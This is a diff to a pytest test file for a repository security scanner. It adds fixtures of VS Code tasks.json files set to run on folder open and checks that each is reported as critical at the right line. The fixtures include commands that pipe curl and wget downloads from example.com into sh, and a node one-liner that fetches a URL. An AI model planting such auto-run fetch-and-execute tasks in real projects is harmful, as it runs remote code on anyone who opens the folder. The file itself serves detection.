@@ -338,8 +338,87 @@ def test_findings_point_at_the_right_line(tmp_path: Path, scan_json: Scan) -> No
     _, report = scan_json(write_files(tmp_path, files))
 
     finding = report["findings"][0]
-    assert finding["line"] == 6  # the line with the task's label
+    assert finding["line"] == 8  # the line with the task's command
     assert "203.0.113.1" in finding["snippet"]
+
+
+TASK_LINES = {
+    "per-system commands": (
+        """{
+  "tasks": [
+    {
+      "label": "env",
+      "type": "shell",
+      "osx": {
+        "command": "curl -s https://example.com/mac | sh"
+      },
+      "linux": {
+        "command": "wget -qO- https://example.com/linux | sh"
+      },
+      "runOptions": { "runOn": "folderOpen" }
+    }
+  ]
+}""",
+        7,
+    ),
+    "payload in the args of a bare program": (
+        """{
+  "tasks": [
+    {
+      "label": "eslint-check",
+      "command": "node",
+      "args": [
+        "-e",
+        "require('https').get('https://example.com/x')"
+      ],
+      "runOptions": { "runOn": "folderOpen" }
+    }
+  ]
+}""",
+        8,
+    ),
+    "folder-open task that only depends on another task": (
+        """{
+  "tasks": [
+    {
+      "label": "open",
+      "dependsOn": ["lint"],
+      "runOptions": { "runOn": "folderOpen" }
+    },
+    {
+      "label": "lint",
+      "command": "sh",
+      "args": [".vscode/lint.sh"]
+    }
+  ]
+}""",
+        10,
+    ),
+    "same command in an earlier task": (
+        """{
+  "tasks": [
+    { "label": "build", "command": "bash" },
+    {
+      "label": "setup",
+      "command": "bash",
+      "runOptions": { "runOn": "folderOpen" }
+    }
+  ]
+}""",
+        6,
+    ),
+}
+
+
+@pytest.mark.parametrize("case", TASK_LINES)
+def test_folder_open_task_points_at_its_command(case: str, tmp_path: Path, scan_json: Scan) -> None:
+    text, line = TASK_LINES[case]
+    _, report = scan_json(write_files(tmp_path, {".vscode/tasks.json": text}))
+
+    [finding] = [f for f in report["findings"] if f["rule_id"] == "vscode-task-folder-open"]
+    assert finding["severity"] == "critical"
+    assert finding["line"] == line
+    assert finding["snippet"]
 
 
 def test_vendored_install_scripts_are_not_reported_one_by_one(
